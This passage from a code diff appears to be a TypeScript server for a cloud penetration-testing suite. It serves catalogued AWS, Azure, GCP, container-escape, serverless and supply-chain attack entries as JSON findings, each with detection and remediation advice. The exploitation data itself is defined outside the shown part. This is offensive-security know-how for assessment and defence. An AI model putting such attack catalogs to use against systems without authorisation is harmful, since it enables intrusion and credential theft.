+   763→    remediation: 'Hardened runners, pinned actions, environment protection'
+   764→  },
+   765→  {
+   766→    type: 'Dependency',
+   767→    name: 'NPM/PyPI Package Hijack',
+   768→    severity: 'high',
+   769→    description: 'Taking over abandoned package to inject malware',
+   770→    example: 'event-stream incident, colors/faker maintainer change',
+   771→    detection: 'Dependency review, license changes, publish notifications',
+   772→    remediation: 'Pin dependencies, private registries, automated review'
+   773→  },
+   774→  {
+   775→    type: 'Kubernetes',
+   776→    name: 'Admission Controller Bypass',
+   777→    severity: 'critical',
+   778→    description: 'Misconfigured or missing admission controllers allowing malicious workloads',
+   779→    example: 'Bypassing PodSecurityPolicy with priorityClass override',
+   780→    detection: 'Audit logging, admission webhook responses',
+   781→    remediation: 'Validating webhooks, PSA enforcement, OPA Gatekeeper'
+   782→  }
+   783→];
+   784→
+   785→// ============================================================================
+   786→// HTTP Server
+   787→// ============================================================================
+   788→
+   789→const server = serve({
+   790→  port: PORT,
+   791→  
+   792→  async fetch(req: Request): Promise<Response> {
+   793→    const url = new URL(req.url);
+   794→    const path = url.pathname;
+   795→    
+   796→    const headers = {
+   797→      'Content-Type': 'application/json',
+   798→      'Access-Control-Allow-Origin': '*',
+   799→      'Access-Control-Allow-Methods': 'GET, POST, OPTIONS',
+   800→      'Access-Control-Allow-Headers': 'Content-Type'
+   801→    };
+   802→    
+   803→    if (req.method === 'OPTIONS') {
+   804→      return new Response(null, { status: 204, headers });
+   805→    }
+   806→    
+   807→    try {
+   808→      // Health check
+   809→      if (path === '/health' || path === '/') {
+   810→        return Response.json({
+   811→          status: 'ok',
+   812→          service: 'Cloud Penetration Testing Suite',
+   813→          version: '1.0.0',
+   814→          port: PORT,
+   815→          providers: ['AWS', 'Azure', 'GCP'],
+   816→          categories: [
+   817→            'Storage Security',
+   818→            'IAM & Privilege Escalation',
+   819→            'Serverless Security',
+   820→            'Container Security',
+   821→            'Network Security',
+   822→            'Supply Chain Security',
+   823→            'Identity Federation',
+   824→            'Multi-Cloud Assessment'
+   825→          ],
+   826→          endpoints: [
+   827→            'POST /api/aws/test',
+   828→            'POST /api/azure/test',
+   829→            'POST /api/gcp/test',
+   830→            'POST /api/container/escape',
+   831→            'POST /api/serverless/attack',
+   832→            'POST /api/supply-chain/assess',
+   833→            'GET /api/attacks/library',
+   834→            'GET /health'
+   835→          ],
+   836→          uptime: process.uptime(),
+   837→          timestamp: new Date().toISOString()
+   838→        }, { headers });
+   839→      }
+   840→      
+   841→      // AWS Security Test
+   842→      if (path === '/api/aws/test' && req.method === 'POST') {
+   843→        const body = await req.json();
+   844→        const { testCategory, target } = body;
+   845→        
+   846→        let findings: CloudFinding[] = [];
+   847→        
+   848→        switch (testCategory) {
+   849→          case 's3':
+   850→            AWS_TESTS.s3_misconfigurations.forEach(test => {
+   851→              findings.push({
+   852→                id: test.id,
+   853→                title: test.name,
+   854→                severity: test.severity as any,
+   855→                provider: 'aws',
+   856→                category: 'Storage Security',
+   857→                description: test.test,
+   858→                impact: 'Data breach, data loss, compliance violation',
+   859→                remediation: test.remediation,
+   860→                evidence: {
+   861→                  testCommand: test.command,
+   862→                  indicators: test.indicators
+   863→                }
+   864→              });
+   865→            });
+   866→            break;
+   867→            
+   868→          case 'iam':
+   869→            AWS_TESTS.iam_privilege_escalation.forEach(tech => {
+   870→              findings.push({
+   871→                id: tech.id,
+   872→                title: tech.name,
+   873→                severity: tech.severity as any,
+   874→                provider: 'aws',
+   875→                category: 'IAM & Privilege Escalation',
+   876→                description: tech.technique,
+   877→                impact: 'Full account compromise, data exfiltration, persistence',
+   878→                remediation: `Implement least privilege. Monitor CloudTrail for: ${tech.requiredPermissions.join(', ')}`,
+   879→                evidence: {
+   880→                  requiredPermissions: tech.requiredPermissions,
+   881→                  exploitationCode: tech.exploitation,
+   882→                  detectionMethod: tech.detection
+   883→                }
+   884→              });
+   885→            });
+   886→            break;
+   887→            
+   888→          case 'lambda':
+   889→            AWS_TESTS.lambda_attacks.forEach(attack => {
+   890→              findings.push({
+   891→                id: attack.id,
+   892→                title: attack.name,
+   893→                severity: attack.severity as any,
+   894→                provider: 'aws',
+   895→                category: 'Serverless Security',
+   896→                description: attack.description,
+   897→                impact: 'Credential theft, data exfiltration, persistent access',
+   898→                remediation: 'Implement least privilege for Lambda roles, monitor invocations',
+   899→                evidence: {
+   900→                  exploitationCode: attack.exploitation,
+   901→                  detectionMethod: attack.detection
+   902→                }
+   903→              });
+   904→            });
+   905→            break;
+   906→            
+   907→          case 'network':
+   908→            AWS_TESTS.network_security.forEach(test => {
+   909→              findings.push({
+   910→                id: test.id,
+   911→                title: test.name,
+   912→                severity: test.severity as any,
+   913→                provider: 'aws',
+   914→                category: 'Network Security',
+   915→                description: test.test,
+   916→                impact: 'Unauthorized network access, lateral movement',
+   917→                remediation: test.remediation,
+   918→                evidence: {
+   919→                  testCommand: test.command,
+   920→                  indicators: test.indicators
+   921→                }
+   922→              });
+   923→            });
+   924→            break;
+   925→            
+   926→          default:
+   927→            // Run all AWS tests
+   928→            [...AWS_TESTS.s3_misconfigurations, ...AWS_TESTS.iam_privilege_escalation.slice(0, 3)].forEach(test => {
+   929→              findings.push({
+   930→                id: test.id,
+   931→                title: test.name,
+   932→                severity: test.severity as any,
+   933→                provider: 'aws',
+   934→                category: 'General',
+   935→                description: test.test || test.technique,
+   936→                impact: 'Various security impacts',
+   937→                remediation: test.remediation || 'Follow AWS security best practices'
+   938→              });
+   939→            });
+   940→        }
+   941→        
+   942→        return Response.json({
+   943→          success: true,
+   944→          provider: 'AWS',
+   945→          target: target || 'Not specified',
+   946→          testCategory: testCategory || 'all',
+   947→          findingsCount: findings.length,
+   948→          criticalFindings: findings.filter(f => f.severity === 'critical').length,
+   949→          findings,
+   950→          summary: {
+   951→            riskScore: Math.min(100, findings.filter(f => f.severity === 'critical').length * 25 +
+   952→                                      findings.filter(f => f.severity === 'high').length * 15 +
+   953→                                      findings.filter(f => f.severity === 'medium').length * 5),
+   954→            recommendations: [
+   955→              'Enable AWS Security Hub for continuous monitoring',
+   956→              'Configure Amazon GuardDuty for threat detection',
+   957→              'Implement AWS Config rules for compliance',
+   958→              'Enable VPC Flow Logs for network visibility',
+   959→              'Regularly rotate access keys and credentials',
+   960→              'Implement SCPs at organization root level'
+   961→            ]
+   962→          }
+   963→        }, { headers });
+   964→      }
+   965→      
+   966→      // Azure Security Test
+   967→      if (path === '/api/azure/test' && req.method === 'POST') {
+   968→        const body = await req.json();
+   969→        const { testCategory, target } = body;
+   970→        
+   971→        let findings: CloudFinding[] = [];
+   972→        
+   973→        const allAzureTests = [
+   974→          ...AZURE_TESTS.storage_issues,
+   975→          ...AZURE_TESTS.ad_abuse,
+   976→          ...AZURE_TESTS.key_vault
+   977→        ];
+   978→        
+   979→        const testsToRun = testCategory 
+   980→          ? allAzureTests.filter(t => t.id.includes(testCategory))
+   981→          : allAzureTests;
+   982→        
+   983→        testsToRun.forEach(test => {
+   984→          findings.push({
+   985→            id: test.id,
+   986→            title: test.name,
+   987→            severity: test.severity as any,
+   988→            provider: 'azure',
+   989→            category: test.id.includes('storage') ? 'Storage Security' :
+   990→                     test.id.includes('ad') ? 'Identity & Access' : 'Key Management',
+   991→            description: test.test,
+   992→            impact: 'Data exposure, privilege escalation, credential theft',
+   993→            remediation: test.remediation,
+   994→            evidence: {
+   995→              testCommand: test.command,
+   996→              indicators: test.indicators
+   997→            }
+   998→          });
+   999→        });
+  1000→        
+  1001→        return Response.json({
+  1002→          success: true,
+  1003→          provider: 'Azure',
+  1004→          target: target || 'Not specified',
+  1005→          findingsCount: findings.length,
+  1006→          findings,
+  1007→          summary: {
+  1008→            riskScore: Math.min(100, findings.length * 10),
+  1009→            recommendations: [
+  1010→              'Enable Microsoft Defender for Cloud',
+  1011→              'Configure Azure Security Center standards',
+  1012→              'Implement Azure AD Conditional Access',
+  1013→              'Enable diagnostic logging for all resources',
+  1014→              'Use Azure Private Links where possible',
+  1015→              'Review Azure AD app registrations regularly'
+  1016→            ]
+  1017→          }
+  1018→        }, { headers });
+  1019→      }
+  1020→      
+  1021→      // GCP Security Test
+  1022→      if (path === '/api/gcp/test' && req.method === 'POST') {
+  1023→        const body = await req.json();
+  1024→        const { testCategory, target } = body;
+  1025→        
+  1026→        let findings: CloudFinding[] = [];
+  1027→        
+  1028→        const allGcpTests = [
+  1029→          ...GCP_TESTS.storage,
+  1030→          ...GCP_TESTS.iam
+  1031→        ];
+  1032→        
+  1033→        const testsToRun = testCategory
+  1034→          ? allGcpTests.filter(t => t.id.includes(testCategory))
+  1035→          : allGcpTests;
+  1036→        
+  1037→        testsToRun.forEach(test => {
+  1038→          findings.push({
+  1039→            id: test.id,
+  1040→            title: test.name,
+  1041→            severity: test.severity as any,
+  1042→            provider: 'gcp',
+  1043→            category: test.id.includes('storage') ? 'Storage Security' : 'IAM & Security',
+  1044→            description: test.test,
+  1045→            impact: 'Data exposure, unauthorized access',
+  1046→            remediation: test.remediation || 'Follow GCP security best practices',
+  1047→            evidence: {
+  1048→              testCommand: test.command,
+  1049→              indicators: test.indications || test.indicators
+  1050→            }
+  1051→          });
+  1052→        });
+  1053→        
+  1054→        return Response.json({
+  1055→          success: true,
+  1056→          provider: 'GCP',
+  1057→          target: target || 'Not specified',
+  1058→          findingsCount: findings.length,
+  1059→          findings,
+  1060→          summary: {
+  1061→            riskScore: Math.min(100, findings.length * 12),
+  1062→            recommendations: [
+  1063→              'Enable Security Command Center Premium tier',
+  1064→              'Configure Organization Policy constraints',
+  1065→              'Implement VPC Service Controls',
+  1066→              'Enable Cloud Audit Logs export',
+  1067→              'Use Workload Identity instead of service account keys',
+  1068→              'Enable Binary Authorization for GKE'
+  1069→            ]
+  1070→          }
+  1071→        }, { headers });
+  1072→      }
+  1073→      
+  1074→      // Container Escape Tests
+  1075→      if (path === '/api/container/escape' && req.method === 'POST') {
+  1076→        const body = await req.json();
+  1077→        const { runtime, testAll } = body;
+  1078→        
+  1079→        const vectors = testAll 
+  1080→          ? CONTAINER_ESCAPE_VECTORS 
+  1081→          : CONTAINER_ESCAPE_VECTORS.filter(v => 
+  1082→              !runtime || v.name.toLowerCase().includes(runtime.toLowerCase())
+  1083→            );
+  1084→        
+  1085→        return Response.json({
+  1086→          success: true,
+  1087→          category: 'Container Security',
+  1088→          escapeVectors: vectors.map(v => ({
+  1089→            name: v.name,
+  1090→            technique: v.technique,
+  1091→            difficulty: v.difficulty,
+  1092→            description: v.description,
+  1093→            detection: v.detection,
+  1094→            mitigation: v.mitigation,
+  1095→            hasExample: !!v.codeExample
+  1096→          })),
+  1097→          summary: {
+  1098→            totalVectors: vectors.length,
+  1099→            easyEscapes: vectors.filter(v => v.difficulty === 'easy').length,
+  1100→            mediumEscapes: vectors.filter(v => v.difficulty === 'medium').length,
+  1101→            hardEscapes: vectors.filter(v => v.difficulty === 'hard').length,
+  1102→            topMitigations: [
+  1103→              'Never run containers as root or privileged',
+  1104→              'Drop all capabilities and add only what\'s needed',
+  1105→              'Use read-only root filesystem',
+  1106→              'Implement Pod Security Standards/Admission Controllers',
+  1107→              'Enable runtime security monitoring (Falco, Aqua)',
+  1108→              'Scan images for vulnerabilities before deployment',
+  1109→              'Use minimal/distroless base images',
+  1110→              'Implement network policies to limit container communication'
+  1111→            ]
+  1112→          }
+  1113→        }, { headers });
+  1114→      }
+  1115→      
+  1116→      // Serverless Attack Simulation
+  1117→      if (path === '/api/serverless/attack' && req.method === 'POST') {
+  1118→        const body = await req.json();
+  1119→        const { platform, attackType } = body;
+  1120→        
+  1121→        const attacks = attackType
+  1122→          ? SERVERLESS_ATTACKS.filter(a => 
+  1123→              a.name.toLowerCase().includes(attackType.toLowerCase()) ||
+  1124→              a.target.toLowerCase().includes(platform?.toLowerCase() || '')
+  1125→            )
+  1126→          : SERVERLESS_ATTACKS;
+  1127→        
+  1128→        return Response.json({
+  1129→          success: true,
+  1130→          category: 'Serverless Security',
+  1131→          attacks: attacks.map(a => ({
+  1132→            name: a.name,
+  1133→            target: a.target,
+  1134→            description: a.description,
+  1135→            prerequisites: a.prerequisites,
+  1136→            steps: a.steps,
+  1137→            impact: a.impact,
+  1138→            detection: a.detection,
+  1139→            prevention: a.prevention
+  1140→          })),
+  1141→          summary: {
+  1142→            totalAttacks: attacks.length,
+  1143→            platforms: [...new Set(attacks.map(a => a.target))],
+  1144→            defenseRecommendations: [
+  1145→              'Implement function-level IAM roles with least privilege',
+  1146→              'Use environment variable encryption (Secrets Manager, Parameter Store)',
+  1147→              'Enable X-Ray tracing for request tracking',
+  1148→              'Set up CloudWatch alarms for anomalous behavior',
+  1149→              'Validate and sanitize all inputs from event sources',
+  1150→              'Pin all dependencies and scan for vulnerabilities',
+  1151→              'Use reserved concurrency to prevent DoS',
+  1152→              'Implement function URL authentication'
+  1153→            ]
+  1154→          }
+  1155→        }, { headers });
+  1156→      }
+  1157→      
+  1158→      // Supply Chain Assessment
+  1159→      if (path === '/api/supply-chain/assess' && req.method === 'POST') {
+  1160→        const body = await req.json();
+  1161→        const { scope } = body;
+  1162→        
+  1163→        const risks = scope
+  1164→          ? SUPPLY_CHAIN_RISKS.filter(r => 
+  1165→              r.type.toLowerCase().includes(scope.toLowerCase())
+  1166→            )
+  1167→          : SUPPLY_CHAIN_RISKS;
+  1168→        
+  1169→        return Response.json({
+  1170→          success: true,
+  1171→          category: 'Supply Chain Security',
+  1172→          risks: risks.map(r => ({
+  1173→            type: r.type,
+  1174→            name: r.name,
+  1175→            severity: r.severity,
+  1176→            description: r.description,
+  1177→            example: r.example,
+  1178→            detection: r.detection,
+  1179→            remediation: r.remediation
+  1180→          })),
+  1181→          summary: {
+  1182→            totalRisks: risks.length,
+  1183→            criticalRisks: risks.filter(r => r.severity === 'critical').length,
+  1184→            riskCategories: [...new Set(risks.map(r => r.type))],
+  1185→            frameworkMappings: {
+  1186→              'SLSA': 'Supply-chain Levels for Software Artifacts',
+  1187→              'SSDF': 'NIST Secure Software Development Framework',
+  1188→              'CISA': 'CISA Software Supply Chain Security Guidance',
+  1189→              'OWASP': 'OWASP Software Supply Chain Security Top 10'
+  1190→            },
+  1191→            recommendations: [
+  1192→              'Implement SLSA build levels (aim for L3+)',
+  1193→              'Sign all artifacts and verify signatures',
+  1194→              'Use Software Bill of Materials (SBOM)',
+  1195→              'Pin dependencies and automate vulnerability scanning',
+  1196→              'Implement private package registries',
+  1197→              'Require code review for infrastructure changes',
+  1198→              'Use hardened build environments',
+  1199→              'Monitor for typosquatting and dependency confusion'
+  1200→            ]
+  1201→          }
+  1202→        }, { headers });
+  1203→      }
+  1204→      
+  1205→      // Get Attack Library
+  1206→      if (path === '/api/attacks/library' && req.method === 'GET') {
+  1207→        const category = url.searchParams.get('category');
+  1208→        const provider = url.searchParams.get('provider');
+  1209→        
+  1210→        let library: any = {};
+  1211→        
+  1212→        if (!category && !provider) {
+  1213→          library = {
+  1214→            aws: {
+  1215→              s3: AWS_TESTS.s3_misconfigurations.length,
+  1216→              iam: AWS_TESTS.iam_privilege_escalation.length,
+  1217→              lambda: AWS_TESTS.lambda_attacks.length,
+  1218→              network: AWS_TESTS.network_security.length
+  1219→            },
+  1220→            azure: {
+  1221→              storage: AZURE_TESTS.storage_issues.length,
+  1222→              ad: AZURE_TESTS.ad_abuse.length,
+  1223→              keyVault: AZURE_TESTS.key_vault.length
+  1224→            },
+  1225→            gcp: {
+  1226→              storage: GCP_TESTS.storage.length,
+  1227→              iam: GCP_TESTS.iam.length
+  1228→            },
+  1229→            container: CONTAINER_ESCAPE_VECTORS.length,
+  1230→            serverless: SERVERLESS_ATTACKS.length,
+  1231→            supplyChain: SUPPLY_CHAIN_RISKS.length
+  1232→          };
+  1233→        }
+  1234→        
+  1235→        return Response.json({
+  1236→          success: true,
+  1237→          totalAttacks: Object.values(AWS_TESTS).flat().length +
+  1238→                        Object.values(AZURE_TESTS).flat().length +
+  1239→                        Object.values(GCP_TESTS).flat().length +
+  1240→                        CONTAINER_ESCAPE_VECTORS.length +
+  1241→                        SERVERLESS_ATTACKS.length +
+  1242→                        SUPPLY_CHAIN_RISKS.length,
+  1243→          library,
+  1244→          categories: [
+  1245→            { id: 'aws-s3', name: 'AWS S3 Misconfiguration', count: AWS_TESTS.s3_misconfigurations.length },
+  1246→            { id: 'aws-iam', name: 'AWS IAM Escalation', count: AWS_TESTS.iam_privilege_escalation.length },
+  1247→            { id: 'aws-lambda', name: 'AWS Lambda Attacks', count: AWS_TESTS.lambda_attacks.length },
+  1248→            { id: 'azure-storage', name: 'Azure Storage Issues', count: AZURE_TESTS.storage_issues.length },
+  1249→            { id: 'azure-ad', name: 'Azure AD Abuse', count: AZURE_TESTS.ad_abuse.length },
+  1250→            { id: 'container-escape', name: 'Container Escape', count: CONTAINER_ESCAPE_VECTORS.length },
+  1251→            { id: 'serverless', name: 'Serverless Attacks', count: SERVERLESS_ATTACKS.length },
+  1252→            { id: 'supply-chain', name: 'Supply Chain', count: SUPPLY_CHAIN_RISKS.length }
+  1253→          ]
+  1254→        }, { headers });
+  1255→      }
+  1256→      
+  1257→      // 404
+  1258→      return Response.json({
+  1259→        error: 'Not found',
+  1260→        availableEndpoints: [
+  1261→          'GET /health',
+  1262→          'POST /api/aws/test',
+  1263→          'POST /api/azure/test',
+  1264→          'POST /api/gcp/test',
+  1265→          'POST /api/container/escape',
+  1266→          'POST /api/serverless/attack',
+  1267→          'POST /api/supply-chain/assess',
+  1268→          'GET /api/attacks/library'
+  1269→        ]
+  1270→      }, { status: 404, headers });
+  1271→      
+  1272→    } catch (error) {
+  1273→      console.error('Error:', error);
+  1274→      return Response.json({
+  1275→        error: 'Internal server error',
+  1276→        message: error instanceof Error ? error.message : 'Unknown error'
+  1277→      }, { status: 500, headers });
+  1278→    }
+  1279→  }
+  1280→});
+  1281→
+  1282→console.log(`[SECURITI] Cloud Penetration Testing Suite running on port ${PORT}`);
+  1283→console.log(`[SECURITI] AWS Tests: ${Object.values(AWS_TESTS).flat().length}`);
+  1284→console.log(`[SECURITI] Azure Tests: ${Object.values(AZURE_TESTS).flat().length}`);
+  1285→console.log(`[SECURITI] GCP Tests: ${Object.values(GCP_TESTS).flat().length}`);
+  1286→console.log(`[SECURITI] Container Escapes: ${CONTAINER_ESCAPE_VECTORS.length}`);
+  1287→console.log(`[SECURITI] Serverless Attacks: ${SERVERLESS_ATTACKS.length}`);
+  1288→
+  1289→export { server };
+  1290→
